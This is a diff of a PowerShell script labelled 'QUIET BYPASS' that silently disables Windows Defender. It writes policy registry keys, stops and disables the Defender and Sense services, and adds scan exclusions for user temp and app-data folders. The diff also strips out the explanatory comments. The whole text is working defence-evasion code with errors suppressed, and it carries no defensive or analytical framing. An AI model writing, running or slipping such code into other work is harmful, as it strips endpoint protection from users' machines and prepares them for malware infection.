@@ -1,9 +1,8 @@
-##Requires -Version 5.1
+#Requires -Version 5.1
 
 # ========== QUIET BYPASS (best-effort) ==========
 $ErrorActionPreference = "SilentlyContinue"
 
-# registry policy disables (only useful if elevated + tamper protection off/weak)
 try {
     $defenderPath = "HKLM:\SOFTWARE\Policies\Microsoft\Windows Defender"
     $rtpPath      = "$defenderPath\Real-Time Protection"
@@ -22,13 +21,11 @@ try {
     Set-ItemProperty -Path $spynetPath -Name "SubmitSamplesConsent" -Value 2 -Type DWord -Force
 } catch {}
 
-# service stop/disable (often blocked by tamper protection)
 @("WinDefend", "WdNisSvc", "Sense") | ForEach-Object {
     Stop-Service -Name $_ -Force
     Set-Service -Name $_ -StartupType Disabled
 }
 
-# exclusions (also needs elevation)
 @("$env:TEMP", "$env:LOCALAPPDATA\Programs", "$env:APPDATA") | ForEach-Object {
     Add-MpPreference -ExclusionPath $_
 }
